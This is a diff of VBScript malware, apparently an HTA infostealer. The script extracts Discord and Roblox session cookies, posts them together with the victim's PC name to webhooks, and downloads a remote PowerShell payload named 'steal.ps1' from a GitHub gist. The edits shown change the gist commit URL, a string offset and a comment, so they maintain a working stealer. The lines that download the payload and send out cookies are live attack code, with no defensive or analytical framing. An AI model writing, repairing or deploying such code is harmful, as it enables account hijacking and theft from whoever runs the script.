@@ -43,7 +43,7 @@ If InStr(initData, "DISCORD|") > 0 Then
     Next
 End If
 
-' Roblox Cookie (profile embed)
+' Roblox Cookie (profile card)
 If InStr(initData, "ROBLOX|") > 0 Then
     Dim lines2 : lines2 = Split(initData, vbCrLf)
     Dim l2
@@ -122,7 +122,7 @@ window.close()
 Sub PostRobloxLine(line, targetWH, tag)
     Dim p : p = Split(line, "|")
     If UBound(p) < 10 Then
-        Dim legacy : legacy = Mid(line, 8)
+        Dim legacy : legacy = Mid(line, 9)
         Call PostEmbedTo(":cookie: Roblox Cookie" & tag, "PC: " & PC & vbCrLf & vbCrLf & legacy, 10181046, targetWH)
         Exit Sub
     End If
@@ -183,7 +183,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/5c40573426b9591829edf7db5793529e79590e7b/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/aa1c3c99cadfe7c803475dbe86e0cc4868e2b4b8/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
